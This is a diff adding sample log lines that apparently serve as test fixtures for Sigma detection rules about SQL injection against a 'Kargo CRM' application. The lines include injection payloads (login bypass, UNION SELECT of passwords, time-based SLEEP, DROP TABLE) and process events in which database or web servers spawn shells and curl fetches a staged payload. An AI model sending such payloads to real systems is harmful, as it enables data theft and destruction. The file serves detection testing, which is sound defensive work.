@@ -1,0 +1,26 @@
+Kargo CRM unauthenticated SQL injection probe (sample, benign)
+================================================================
+These sample log lines are used ONLY to test the Sigma rules and grep
+queries in this kit. They contain SQL-injection-looking strings in the
+same form real access logs would capture. They are not exploit code.
+
+=== web access log samples (test: detection/sigma_kargo_crm_sqli_logs.yml) ===
+10.20.30.40 - - [23/Dec/2026:07:58:01 +0300] "GET /login.aspx?user=admin'--&pass=x HTTP/1.1" 200 512 "-" "curl/8.5.0"
+10.20.30.40 - - [23/Dec/2026:07:58:03 +0300] "GET /search.aspx?q=UNION%20SELECT%20username,password%20FROM%20users HTTP/1.1" 200 1024 "-" "python-requests/2.32"
+10.20.30.41 - - [23/Dec/2026:07:58:05 +0300] "GET /track.aspx?id=1%20OR%201=1 HTTP/1.1" 500 88 "-" "Mozilla/5.0"
+10.20.30.41 - - [23/Dec/2026:07:58:07 +0300] "GET /track.aspx?id=1%20AND%20SLEEP(5) HTTP/1.1" 200 90 "-" "Mozilla/5.0"
+10.20.30.42 - - [23/Dec/2026:07:58:09 +0300] "POST /api/orders HTTP/1.1" 200 210 "-" "KargoCRM/04.0268 InternalSync"
+10.20.30.43 - - [23/Dec/2026:07:58:11 +0300] "GET /report.php?module=%27%3B%20DROP%20TABLE%20orders-- HTTP/1.1" 500 77 "-" "sqlmap/1.8"
+10.20.30.44 - - [23/Dec/2026:07:58:13 +0300] "GET /index.aspx HTTP/1.1" 200 4096 "-" "Mozilla/5.0"
+
+=== database error log samples (test: sigma_kargo_crm_sqli_db_errors.yml) ===
+[ERROR] 2026-12-23 07:58:03 KargoCRM: Microsoft OLE DB Provider for SQL Server: Unclosed quotation mark after the character string ''.
+[ERROR] 2026-12-23 07:58:05 KargoCRM: SQLSTATE[42000]: Syntax error or access violation: 1064 You have an error in your SQL syntax near '1 OR 1=1'.
+[ERROR] 2026-12-23 07:58:07 KargoCRM: quoted string not properly terminated
+
+=== process creation samples (test: sigma_kargo_crm_sqli_to_command_exec.yml) ===
+{"EventID":1,"ParentImage":"C:\\Program Files\\Microsoft SQL Server\\MSSQL\\Binn\\sqlservr.exe","Image":"C:\\Windows\\System32\\cmd.exe","CommandLine":"cmd /c whoami"}
+{"EventID":1,"ParentImage":"/usr/sbin/apache2","Image":"/bin/sh","CommandLine":"sh -c id"}
+{"EventID":1,"ParentImage":"C:\\Windows\\System32\\inetsrv\\w3wp.exe","Image":"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe","CommandLine":"powershell -enc AAAA"}
+{"EventID":1,"ParentImage":"/usr/sbin/mysqld","Image":"/usr/bin/curl","CommandLine":"curl http://10.20.30.99/stage"}
+{"EventID":1,"ParentImage":"/usr/sbin/cron","Image":"/usr/bin/backup.sh","CommandLine":"backup.sh --nightly"}
